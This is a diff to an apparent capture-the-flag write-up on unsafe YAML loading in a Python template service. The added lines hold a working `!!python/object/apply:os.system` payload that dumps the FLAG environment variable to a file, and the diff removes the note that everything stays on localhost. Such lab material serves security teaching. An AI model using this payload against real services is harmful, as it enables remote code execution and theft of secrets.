@@ -33,16 +33,23 @@ MS-SWIFT (CVE-2025-50460). Only `safe_load` / `SafeLoader` is safe.
 ## Proof of concept
 
 ```bash
-cd challenge-05
-docker build -t templater-c05 -f simulate/Dockerfile .
-docker run --rm templater-c05
+bash challenge-05/simulate/run.sh
 ```
 
 The exact exploit is in `simulate/payload.yml`. The harness starts the service,
 then `simulate/exploit.py` uploads that payload. You will see `id` run on the
 server (its `uid=... gid=...` output), proving code execution just from uploading
-a template. Swap `id` in the payload for any command. Everything stays on
-localhost.
+a template. Swap `id` in the payload for any command.
+
+To capture the flag, upload a template that leaks the process environment:
+
+```yaml
+!!python/object/apply:os.system
+- "echo \"$FLAG\" > /tmp/templater-loot.txt"
+```
+
+Then `cat /tmp/templater-loot.txt`. Nothing exposed the secret over HTTP; code
+execution leaked it.
 
 ## The fix
 
